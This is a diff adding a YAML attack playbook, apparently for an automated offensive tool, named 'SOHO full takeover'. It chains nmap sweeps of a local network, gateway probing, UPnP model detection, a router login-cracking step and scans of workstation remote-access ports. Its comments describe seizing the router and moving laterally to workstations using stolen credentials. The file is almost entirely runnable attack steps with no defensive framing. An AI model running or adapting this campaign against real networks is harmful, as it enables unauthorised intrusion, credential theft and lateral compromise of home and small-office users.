@@ -1,0 +1,38 @@
+# The whole-network campaign, chained.
+#
+# This is the composite: sweep the network, take the router, use the router's
+# credentials and position to reach the workstations, then reuse whatever is
+# found. Order is deliberate - the router first, because it is the one device
+# whose compromise changes what is reachable for everything else.
+id: soho-full-takeover
+name: SOHO full takeover
+stage: access
+applies_to: []
+signature: [device:model, access:admin, credential:any]
+requires: [host:live]
+noise: medium
+blast: high
+timeout: 1800
+success: [access:admin, credential:any]
+produces: [access:admin, credential:any, lateral:moved]
+
+steps:
+  - name: what answers on the LAN
+    run: "timeout 240 nmap -sT -Pn --top-ports 50 --open -T2 {net} -oG - 2>/dev/null | grep -E 'Ports:' | head -40"
+
+  - name: gateway identification
+    run: "timeout 30 curl -sk -o /dev/null -w 'gateway_http=%{http_code}' https://{net} 2>/dev/null; echo"
+
+  - name: router UPnP and model
+    tool: upnp_probe
+    args: {target: "{target}"}
+    keep_going: true
+
+  - name: router login
+    tool: web_crack
+    args: {target: "{url}", max_attempts: 3}
+    keep_going: true
+
+  - name: workstations and servers exposed
+    run: "timeout 240 nmap -sT -Pn -p 22,139,445,3389,5985 -T2 {net} 2>/dev/null | grep -E 'open|Nmap scan' | head -50"
+    keep_going: true
